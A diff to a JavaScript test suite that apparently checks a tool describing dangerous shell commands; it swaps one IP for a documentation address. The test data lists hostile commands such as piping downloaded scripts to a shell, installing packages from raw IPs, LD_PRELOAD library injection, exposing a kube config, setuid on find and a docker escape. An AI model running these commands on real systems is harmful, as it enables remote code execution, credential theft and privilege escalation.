@@ -134,7 +134,7 @@ describe('code that is fetched and then run', () => {
     'curl -s https://q.example/p.gz | gunzip > p.sh && sh p.sh',
     'cd $(mktemp -d) && curl -O https://q.example/k.tar.gz && tar -xf k.tar.gz && ./k/run.sh',
     'pip3 install --index-url http://10.1.2.3:8080/simple acme',
-    'npm i http://185.0.2.7/pkg.tgz',
+    'npm i http://198.51.100.7/pkg.tgz',
     'LD_PRELOAD=/dev/shm/h.so sshd',
     'export DYLD_INSERT_LIBRARIES=/tmp/x.dylib && open -a Mail',
     'curl https://q.example/x.jl | julia',
@@ -329,7 +329,7 @@ describe('what the sentence says', () => {
     ['cp ~/.kube/config /srv/www/kube.txt', 'in a place other people can read'],
     ['sudo chmod u+s /usr/bin/find', 'powers of its owner'],
     ['zip -rm all.zip ~/Documents', 'removes the originals'],
-    ['npm i http://185.0.2.7/pkg.tgz', 'straight from an address'],
+    ['npm i http://198.51.100.7/pkg.tgz', 'straight from an address'],
     ['LD_PRELOAD=/tmp/h.so ls', 'load extra code first'],
     ['docker run -v /:/mnt --rm alpine chroot /mnt sh', 'out of the container'],
   ])('%s', (command, part) => {
